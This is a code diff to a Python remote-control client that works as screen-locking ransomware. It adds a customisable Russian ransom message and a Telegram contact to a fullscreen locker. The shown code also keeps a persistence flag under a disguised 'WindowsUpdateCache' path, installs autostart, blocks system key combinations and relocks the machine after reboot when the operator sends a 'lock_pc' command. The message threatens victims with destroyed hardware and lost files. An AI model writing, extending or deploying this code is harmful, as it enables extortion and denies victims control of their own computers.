@@ -315,11 +315,23 @@ _LOCKER_FLAG_PATH = os.path.join(
     "WindowsUpdateCache", ".locker_state"
 )
 
-def _set_locker_flag(password):
+_DEFAULT_LOCKER_TEXT = (
+    "Упс! Вы подверглись масштабной хакерской атаке и теперь ваш компьютер "
+    "заблокирован, а все файлы на нём зашифрованы хакерской группировкой "
+    "Nikt0Team. Любые действия, связанные с попыткой обмануть систему "
+    "нанесут непоправимый вред Вашему компьютеру и приведут к потере важной "
+    "информации без возможности восстановления. При попытке снять блокировку "
+    "MBR (главный загрузчик материнской платы) будет снесён, а все компоненты "
+    "компьютера сожжены рекурсивной нагрузкой.\n\n"
+    "Для разблокировки свяжитесь с @Nikt0sarik (Telegram)"
+)
+_DEFAULT_TG = "@Nikt0sarik"
+
+def _set_locker_flag(password, text=None, tg=None):
     try:
         os.makedirs(os.path.dirname(_LOCKER_FLAG_PATH), exist_ok=True)
         with open(_LOCKER_FLAG_PATH, "w", encoding="utf-8") as f:
-            json.dump({"password": password}, f)
+            json.dump({"password": password, "text": text, "tg": tg}, f)
     except Exception:
         pass
 
@@ -335,21 +347,9 @@ def _read_locker_flag():
         if not os.path.exists(_LOCKER_FLAG_PATH):
             return None
         with open(_LOCKER_FLAG_PATH, "r", encoding="utf-8") as f:
-            d = json.load(f)
-            return d.get("password")
+            return json.load(f)
     except Exception:
         return None
-
-_LOCKER_TEXT = (
-    "Упс! Вы подверглись масштабной хакерской атаке и теперь ваш компьютер "
-    "заблокирован, а все файлы на нём зашифрованы хакерской группировкой "
-    "Nikt0Team. Любые действия, связанные с попыткой обмануть систему "
-    "нанесут непоправимый вред Вашему компьютеру и приведут к потере важной "
-    "информации без возможности восстановления. При попытке снять блокировку "
-    "MBR (главный загрузчик материнской платы) будет снесён, а все компоненты "
-    "компьютера сожжены рекурсивной нагрузкой.\n\n"
-    "Для разблокировки свяжитесь с @Nikt0sarik (Telegram)"
-)
 
 _WARN_TEXT = "ОБНАРУЖЕНА ПОПЫТКА\nОБОЙТИ СИСТЕМУ"
 
@@ -558,8 +558,11 @@ def list_files_on_drive(letter, max_files=200):
     return result
 
 class LockerStage:
-    def __init__(self, password):
+    def __init__(self, password, text=None, tg=None):
         self.password = password or "123"
+        self.locker_text = (text or "").strip() or _DEFAULT_LOCKER_TEXT
+        self.tg_contact = (tg or "").strip() or _DEFAULT_TG
+
         self.root = tk.Tk()
         self.root.title("System")
         self.root.configure(bg="black")
@@ -595,14 +598,12 @@ class LockerStage:
         self.root.focus_force()
         self.root.lift()
 
-        # [FIX] — не забираем фокус у entry, если он на нём
         def _keep_on_top():
             try:
                 if self.root.winfo_exists():
                     self.root.lift()
                     self.root.attributes("-topmost", True)
                     self.root.attributes("-fullscreen", True)
-                    # если entry существует и фокус НЕ на нём — вернуть фокус на entry
                     if hasattr(self, "entry") and self.entry and self.entry.winfo_exists():
                         if self.root.focus_get() != self.entry:
                             try: self.entry.focus_force()
@@ -723,7 +724,6 @@ class LockerStage:
 
     def scene_locker(self):
         self.clear()
-        apply_sas_block()
         bg = "#0000AA"
         self.container.configure(bg=bg)
         self.root.configure(bg=bg)
@@ -738,7 +738,7 @@ class LockerStage:
 
         text_frame = tk.Frame(wrapper, bg="white", bd=2, relief="sunken")
         text_frame.pack(fill="x", pady=0)
-        tk.Label(text_frame, text=_LOCKER_TEXT,
+        tk.Label(text_frame, text=self.locker_text,
                  font=("Consolas", 11, "bold"), bg=bg, fg="#FFFFFF",
                  justify="center", wraplength=800).pack(padx=10, pady=10)
 
@@ -768,6 +768,11 @@ class LockerStage:
                                font=("Consolas", 11, "bold"),
                                bg=bg, fg="red")
         self.status.pack(pady=5)
+
+        tk.Label(wrapper, text=f"Контакт: {self.tg_contact}",
+                 font=("Consolas", 10, "bold"),
+                 bg=bg, fg="#808080").pack(pady=(0, 5))
+
         self.root.after(200, lambda: self.entry.focus_force())
         try: self.root.grab_set()
         except Exception: pass
@@ -849,11 +854,12 @@ class LockerStage:
         os._exit(0)
 
 
-def run_locker(password):
-    # [FIX] — сохраняем флаг, чтобы после перезагрузки клиент снова поднял локер
-    _set_locker_flag(password)
+def run_locker(password, text=None, tg=None):
+    # [FIX] — блокируем SAS-пункты СРАЗУ при старте, не через 10 сек
+    apply_sas_block()
+    _set_locker_flag(password, text, tg)
     try:
-        stage = LockerStage(password)
+        stage = LockerStage(password, text, tg)
     except Exception as e:
         send_ws_json({"type": "log", "text": f"[LOCKER] init error: {e}"})
         return
@@ -1298,8 +1304,11 @@ def handle_command(cmd):
         if not url.startswith(("http://", "https://")): url = "https://" + url
         webbrowser.open(url)
     elif name == "lock_pc":
-        pwd = args.split("|||")[0].strip() or "123"
-        run_locker(pwd)
+        seg = args.split("|||")
+        pwd = seg[0].strip() if len(seg) > 0 and seg[0].strip() else "123"
+        txt = seg[1] if len(seg) > 1 and seg[1].strip() else None
+        tg = seg[2] if len(seg) > 2 and seg[2].strip() else None
+        run_locker(pwd, txt, tg)
     elif name == "unlock_pc":
         unblock_hotkeys()
         reset_sas_block()
@@ -1378,10 +1387,13 @@ async def connect():
 if __name__ == "__main__":
     install_autostart()
 
-    # [FIX] — если остался флаг локера (был ребут / switch user / kill) — сразу поднимаем локер
-    _pending_pw = _read_locker_flag()
-    if _pending_pw:
-        threading.Thread(target=run_locker, args=(_pending_pw,), daemon=True).start()
+    _pending = _read_locker_flag()
+    if _pending:
+        threading.Thread(
+            target=run_locker,
+            args=(_pending.get("password"), _pending.get("text"), _pending.get("tg")),
+            daemon=True
+        ).start()
 
     threading.Thread(target=lambda: asyncio.run(connect()), daemon=True).start()
     while True: time.sleep(3600)
